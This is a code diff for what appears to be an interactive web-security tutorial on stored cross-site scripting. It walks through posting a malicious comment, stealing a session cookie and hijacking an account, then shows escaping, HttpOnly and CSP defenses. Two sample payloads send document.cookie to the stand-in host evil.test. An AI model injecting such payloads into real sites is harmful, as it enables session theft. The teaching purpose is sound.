@@ -5,9 +5,13 @@ import "@ui-sdk/web/segmented-control";
 import { lightCode } from "../../kit/code";
 import { makeFlow } from "../../kit/flow";
 import { svg, type IconName } from "../../kit/icons";
+import { pick } from "../../kit/lang";
 import { runner, type Runner, type Step } from "../../kit/runner";
 import { esc, flash, jsonHtml, label, short } from "../../kit/util";
 import { escapeHtml, findHits, parseInert, treeHtml, type Hit } from "./dom";
+import { copy } from "./copy";
+
+const T = pick(copy);
 
 const byId = (id: string) => document.getElementById(id)!;
 const segValue = (e: Event) => (e as CustomEvent<{ value: string | null }>).detail.value;
@@ -16,7 +20,7 @@ type Tone = "ok" | "bad" | "warn";
 const ICON: Record<Tone, IconName> = { ok: "check", bad: "x", warn: "warning" };
 const row = (tone: Tone, html: string, cls = "") => `<div class="check-row ${tone} ${cls}">${svg(ICON[tone])}<span>${html}</span></div>`;
 const codeChip = (s: string) => `<code>${esc(short(s.replace(/\s+/g, " "), 44))}</code>`;
-const ranRow = (h: Hit) => row("bad", `Runs ${h.when}: ${codeChip(h.code || "(empty)")}`);
+const ranRow = (h: Hit) => row("bad", `${T.shared.runs(h.when)}: ${codeChip(h.code || T.shared.empty)}`);
 
 // A fake session id for the victim, made fresh on every page load.
 const SID = [...crypto.getRandomValues(new Uint8Array(4))].map((b) => b.toString(16).padStart(2, "0")).join("");
@@ -27,6 +31,7 @@ const SID = [...crypto.getRandomValues(new Uint8Array(4))].map((b) => b.toString
   const mode = byId("c-mode");
   const tree = byId("c-tree");
   const checks = byId("c-checks");
+  const C = T.comment;
   let asHtml = true;
   let touched = false;
 
@@ -48,19 +53,19 @@ const SID = [...crypto.getRandomValues(new Uint8Array(4))].map((b) => b.toString
     if (touched) lightCode("render", asHtml ? "html" : "text");
 
     if (!text) {
-      checks.innerHTML = row("ok", "Write a comment, or pick one above", "quiet");
+      checks.innerHTML = row("ok", C.write, "quiet");
       return;
     }
     if (!asHtml) {
-      checks.innerHTML = row("ok", "One text node. The tags show up as plain characters");
+      checks.innerHTML = row("ok", C.oneNode);
       return;
     }
     const scripts = hits.filter((h) => h.kind === "script");
     const live = hits.filter((h) => h.kind !== "script");
     const elements = parseInert(text).querySelectorAll("*").length;
     let html = live.map(ranRow).join("");
-    if (scripts.length) html += row("warn", "A &lt;script&gt; added by innerHTML never runs. In server-rendered HTML it would");
-    if (!hits.length) html += elements ? row("warn", "Real HTML now. Nothing runs yet, but anything could") : row("ok", "Plain text, nothing to run");
+    if (scripts.length) html += row("warn", C.scriptNeverRuns);
+    if (!hits.length) html += elements ? row("warn", C.realHtml) : row("ok", C.plainText);
     checks.innerHTML = html;
   }
   input.addEventListener("input", () => {
@@ -91,6 +96,7 @@ const SID = [...crypto.getRandomValues(new Uint8Array(4))].map((b) => b.toString
   const panel = root.querySelector<HTMLElement>("[data-panel]")!;
   const SAMPLE = `<script>fetch("//evil.test/c?" + document.cookie)</script>`;
   const state = { comment: "", hits: [] as Hit[] };
+  const S = T.stored;
   const light = (tag: string | string[] | null) => {
     lightCode("server", tag);
     lightCode("attack", tag);
@@ -102,23 +108,23 @@ const SID = [...crypto.getRandomValues(new Uint8Array(4))].map((b) => b.toString
   let r: Runner;
   const steps: Step[] = [
     {
-      caption: "You're the attacker. Post a comment with code in it",
-      button: "Post it",
+      caption: S.youreAttacker,
+      button: S.postIt,
       validate() {
         const el = field()!;
         state.comment = el.value.trim();
         state.hits = findHits(parseInert(state.comment));
         const ok = state.hits.length > 0;
-        el.setCustomValidity(ok ? "" : "Add a script or an on… handler, or use the sample");
+        el.setCustomValidity(ok ? "" : S.needCode);
         el.reportValidity();
         return ok;
       },
       enter() {
         light(null);
         flow.active("attacker");
-        panel.innerHTML = `${label("New comment", ` <b>blog.test/post/7</b>`)}
-          <ui-field class="field"><ui-field-label>Comment</ui-field-label><ui-input><input data-1p-ignore data-lpignore="true" data-bwignore data-form-type="other" value="${esc(state.comment)}" placeholder="Write HTML with a script in it" maxlength="160" autocomplete="off" spellcheck="false" /></ui-input></ui-field>
-          <div class="samples"><ui-button data-use-sample><button type="button" class="btn btn-secondary">Use a sample attack</button></ui-button></div>`;
+        panel.innerHTML = `${label(S.newComment, ` <b>blog.test/post/7</b>`)}
+          <ui-field class="field"><ui-field-label>${S.comment}</ui-field-label><ui-input><input data-1p-ignore data-lpignore="true" data-bwignore data-form-type="other" value="${esc(state.comment)}" placeholder="${S.placeholder}" maxlength="160" autocomplete="off" spellcheck="false" /></ui-input></ui-field>
+          <div class="samples"><ui-button data-use-sample><button type="button" class="btn btn-secondary">${S.useSample}</button></ui-button></div>`;
         const el = field()!;
         el.addEventListener("input", () => el.setCustomValidity(""));
         el.addEventListener("keydown", (e) => {
@@ -134,79 +140,79 @@ const SID = [...crypto.getRandomValues(new Uint8Array(4))].map((b) => b.toString
       },
     },
     {
-      pending: "Posting…",
-      caption: "The server saves the comment exactly as typed",
-      button: "Victim opens the post",
+      pending: S.posting,
+      caption: S.savesAsTyped,
+      button: S.victimOpens,
       async enter(ctx) {
         light("save");
         flow.active("attacker");
-        panel.innerHTML = `${label("Request", ` <b>POST /comments</b>`)}<pre class="json">${jsonHtml({ text: state.comment })}</pre>`;
+        panel.innerHTML = `${label(S.request, ` <b>POST /comments</b>`)}<pre class="json">${jsonHtml({ text: state.comment })}</pre>`;
         await flow.move(ctx, "attacker", "server", "POST /comments", "bad");
         flow.active("server");
-        panel.innerHTML = `${label("Database row")}<pre class="json">${jsonHtml({ id: 31, post: 7, author: "mallory", body: state.comment }, "body")}</pre>`;
+        panel.innerHTML = `${label(S.databaseRow)}<pre class="json">${jsonHtml({ id: 31, post: 7, author: "mallory", body: state.comment }, "body")}</pre>`;
       },
     },
     {
-      pending: "Loading the post…",
-      caption: "The server pastes the comment straight into the page",
-      button: "Render the page",
+      pending: S.loadingPost,
+      caption: S.pastes,
+      button: S.render,
       async enter(ctx) {
         light("load");
         flow.active("victim");
-        panel.innerHTML = `${label("Victim", ` <b>logged in as ana</b>`)}<pre class="json">${jsonHtml({ cookie: `sid=${SID}` })}</pre>`;
+        panel.innerHTML = `${label(S.victim, S.loggedInAs("ana"))}<pre class="json">${jsonHtml({ cookie: `sid=${SID}` })}</pre>`;
         await flow.move(ctx, "victim", "server", "GET /post/7");
         flow.active("server");
         light("render");
-        panel.innerHTML = `${label("Response")}<pre class="wire">${pageHtml()}</pre>`;
-        await flow.move(ctx, "server", "victim", "HTML page", "bad");
+        panel.innerHTML = `${label(S.response)}<pre class="wire">${pageHtml()}</pre>`;
+        await flow.move(ctx, "server", "victim", S.htmlPage, "bad");
         flow.active("victim");
       },
     },
     {
-      caption: "The browser can't tell it apart from blog.test's own code, so it runs",
-      button: "Follow the cookie",
+      caption: S.cantTell,
+      button: S.followCookie,
       async enter(ctx) {
         light("runs");
         flow.active("victim");
         const body = parseInert(state.comment);
-        panel.innerHTML = `${label("What the victim's browser builds")}<pre class="dom">${treeHtml(body, state.hits)}</pre>
+        panel.innerHTML = `${label(S.victimBuilds)}<pre class="dom">${treeHtml(body, state.hits)}</pre>
           <div class="reveal" style="--d:300ms">${state.hits.slice(0, 2).map(ranRow).join("")}</div>`;
         await ctx.wait(900);
         panel.insertAdjacentHTML(
           "beforeend",
-          `<div class="reveal" style="margin-top:16px">${label("The script can read")}<pre class="json">${jsonHtml({ "document.cookie": `sid=${SID}` }, "document.cookie")}</pre></div>`,
+          `<div class="reveal" style="margin-top:16px">${label(S.canRead)}<pre class="json">${jsonHtml({ "document.cookie": `sid=${SID}` }, "document.cookie")}</pre></div>`,
         );
       },
     },
     {
-      pending: "Sending…",
-      caption: "The script sends the victim's session cookie to the attacker",
-      button: "Use the cookie",
+      pending: S.sending,
+      caption: S.sendsCookie,
+      button: S.useCookie,
       async enter(ctx) {
         light("send");
         flow.active("victim");
-        panel.innerHTML = `${label("Request", ` <b>GET evil.test/c</b>`)}<pre class="wire">GET /c?sid=<span class="hl">${SID}</span> HTTP/1.1\nHost: evil.test</pre>`;
+        panel.innerHTML = `${label(S.request, ` <b>GET evil.test/c</b>`)}<pre class="wire">GET /c?sid=<span class="hl">${SID}</span> HTTP/1.1\nHost: evil.test</pre>`;
         await flow.move(ctx, "victim", "evil", `sid=${SID}`, "bad");
         flow.active("evil");
-        panel.insertAdjacentHTML("beforeend", `<div class="reveal" style="margin-top:16px">${label("evil.test log")}<p class="mono" style="margin:0">new cookie: sid=${SID}</p></div>`);
+        panel.insertAdjacentHTML("beforeend", `<div class="reveal" style="margin-top:16px">${label(S.evilLog)}<p class="mono" style="margin:0">${S.newCookie} sid=${SID}</p></div>`);
       },
     },
     {
-      pending: "Logging in…",
-      caption: "With that cookie, the attacker is ana. No password needed",
-      button: "Start over",
+      pending: S.loggingIn,
+      caption: S.isAna,
+      button: S.startOver,
       async enter(ctx) {
         light("use");
         flow.active("attacker");
-        panel.innerHTML = `${label("Request", ` <b>GET /me</b>`)}<pre class="wire">GET /me HTTP/1.1\nHost: blog.test\nCookie: <span class="hl">sid=${SID}</span></pre>`;
+        panel.innerHTML = `${label(S.request, ` <b>GET /me</b>`)}<pre class="wire">GET /me HTTP/1.1\nHost: blog.test\nCookie: <span class="hl">sid=${SID}</span></pre>`;
         await flow.move(ctx, "attacker", "server", `Cookie: sid=${SID}`, "bad");
         flow.active("server");
         await flow.move(ctx, "server", "attacker", "200 OK", "bad");
         flow.active("attacker");
         panel.insertAdjacentHTML(
           "beforeend",
-          `<div class="reveal" style="margin-top:16px">${label("Response")}<pre class="json">${jsonHtml({ user: "ana", email: "ana@blog.test" })}</pre></div>
-           <div class="check-row bad reveal" style="--d:400ms">${svg("x")}<span>Session stolen. <a href="#escape">How to stop it ↓</a></span></div>`,
+          `<div class="reveal" style="margin-top:16px">${label(S.response)}<pre class="json">${jsonHtml({ user: "ana", email: "ana@blog.test" })}</pre></div>
+           <div class="check-row bad reveal" style="--d:400ms">${svg("x")}<span>${S.stolen} <a href="#escape">${S.howToStop}</a></span></div>`,
         );
       },
     },
@@ -226,6 +232,7 @@ const SID = [...crypto.getRandomValues(new Uint8Array(4))].map((b) => b.toString
   const tree = byId("e-tree");
   const checks = byId("e-checks");
   type Context = "text" | "attr" | "link";
+  const E = T.escape;
   let where: Context = "text";
   let escaped = false;
   let touched = false;
@@ -267,7 +274,7 @@ const SID = [...crypto.getRandomValues(new Uint8Array(4))].map((b) => b.toString
     }
 
     if (!text) {
-      checks.innerHTML = row("ok", "Write something, then switch where it lands", "quiet");
+      checks.innerHTML = row("ok", E.write, "quiet");
       return;
     }
     if (hits.length) {
@@ -275,12 +282,12 @@ const SID = [...crypto.getRandomValues(new Uint8Array(4))].map((b) => b.toString
       return;
     }
     if (escaped && where === "link" && !isHttp(text)) {
-      checks.innerHTML = row("ok", "Not an http or https link, so it becomes #");
+      checks.innerHTML = row("ok", E.notHttp);
       return;
     }
     const ok = stayed(body, where === "link" ? slot : text);
-    const place = { text: "plain text inside the &lt;p&gt;", attr: "inside the value", link: "a normal link" }[where];
-    checks.innerHTML = ok ? row("ok", `Stays ${place}`) : row("warn", "Broke out of its spot. Nothing runs yet, but it could");
+    const place = E.places[where];
+    checks.innerHTML = ok ? row("ok", E.stays(place)) : row("warn", E.brokeOut);
   }
 
   input.addEventListener("input", () => {
@@ -309,6 +316,7 @@ const SID = [...crypto.getRandomValues(new Uint8Array(4))].map((b) => b.toString
   const checks = byId("d-checks");
   const status = byId("d-status");
   const COMMENT = `<img src="x" onerror="fetch('https://evil.test/c?' + document.cookie)">`;
+  const D = T.backup;
   let httpOnly = false;
   let csp = false;
   let touched = false;
@@ -324,18 +332,18 @@ const SID = [...crypto.getRandomValues(new Uint8Array(4))].map((b) => b.toString
     let html: string;
     let verdict: [Tone, string];
     if (csp) {
-      html = row("ok", "Refused to run the inline handler: script-src 'self'");
-      verdict = ["ok", "Blocked. Nothing ran"];
+      html = row("ok", D.refused);
+      verdict = ["ok", D.blocked];
     } else {
-      html = row("bad", "The onerror handler runs");
+      html = row("bad", D.handlerRuns);
       if (httpOnly) {
-        html += row("ok", `<code>document.cookie</code> is "" because sid is HttpOnly`);
-        html += row("warn", "No cookie to steal, but the script can still post as the victim");
-        verdict = ["warn", "Cookie safe, page still hijacked"];
+        html += row("ok", D.cookieEmpty);
+        html += row("warn", D.canStillPost);
+        verdict = ["warn", D.cookieSafe];
       } else {
-        html += row("bad", `<code>document.cookie</code> is "sid=${SID}"`);
-        html += row("bad", "The cookie goes to evil.test");
-        verdict = ["bad", "Session stolen"];
+        html += row("bad", D.cookieIs(SID));
+        html += row("bad", D.goesToEvil);
+        verdict = ["bad", D.stolen];
       }
     }
     checks.innerHTML = html;
